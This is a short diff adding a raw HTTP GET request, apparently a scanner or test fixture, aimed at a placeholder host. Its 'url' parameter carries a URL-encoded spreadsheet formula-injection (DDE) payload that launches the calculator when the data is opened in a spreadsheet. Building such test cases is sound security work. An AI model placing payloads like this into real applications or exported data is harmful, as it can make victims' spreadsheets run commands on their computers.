@@ -1,0 +1,4 @@
+GET /a?url=%3Dmsexcel%7C%27%2B%2FC%2Bcalc%27%21A0 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
